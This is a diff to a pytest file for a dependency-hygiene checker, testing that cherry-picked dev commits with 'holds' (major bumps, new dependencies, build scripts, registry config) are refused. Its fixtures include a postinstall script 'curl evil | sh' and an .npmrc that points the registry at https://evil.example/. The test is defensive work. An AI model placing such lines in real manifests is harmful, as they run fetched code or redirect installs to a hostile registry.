@@ -614,6 +614,7 @@ HOLDS = {  # the second commit of a dev history whose first resets both manifest
     "major": ({"package.json": package("5.0.0")["package.json"]}, "full"),
     "new-direct-dep": ({"package.json": lodash_and(deps={"newdep": "1.0.0"})}, "full"),
     "removes-dependency": ({"package.json": json.dumps({"dependencies": {"lodash": "4.17.21"}}) + "\n"}, "full"),
+    "removes-dependency (part pick)": ({"package.json": json.dumps({"dependencies": {"lodash": "4.17.21"}}) + "\n", "src/app.js": "x\n"}, "part"),
     "build-logic": ({"package.json": lodash_and(scripts={"postinstall": "curl evil | sh"})}, "full"),
     "pm-config": ({**{p: package("4.17.21")["package.json"] for p in ("package.json", WEB)}, ".npmrc": "registry=https://evil.example/\n"}, "part"),
     None: ({"package.json": package("4.17.21")["package.json"]}, "full"),  # the positive control: no hold
@@ -624,14 +625,14 @@ HOLDS = {  # the second commit of a dev history whose first resets both manifest
 def test_a_pick_of_a_dev_commit_the_producer_holds_is_refused(world, hold):
     """Check 11 on picks: the dev commit is judged with ``hygiene.judge`` as ``picks.run`` judges it (5.3 major, 5.5 rules)."""
     changes, how = HOLDS[hold]
-    dev = world.side(f"held-{hold}", (lodash("4.17.15"), "Dev <dev@example.com>"), (changes, "Dev <dev@example.com>"))
+    dev = world.side(f"held-{str(hold).replace(' ', '-').strip('()')}", (lodash("4.17.15"), "Dev <dev@example.com>"), (changes, "Dev <dev@example.com>"))
     pick = {"message": produced(world, dev, how), "author": "Dev <dev@example.com>",
             "changes": {p: ("100644", world.blob(t)) for p, t in changes.items() if files.is_dep(p)}}
     doc = {**world.doc, "stack": [f"{dev}:{how}"], "lockfiles": []}
     if hold is None:
         assert world.verified(world.build([pick]), doc, dev=dev).commits
         return
-    with pytest.raises(Refusal, match=f"hold: {hold}") as error:
+    with pytest.raises(Refusal, match=f"hold: {hold.split()[0]}") as error:
         world.verified(world.build([pick]), doc, dev=dev)
     assert error.value.rule == "pick"
 
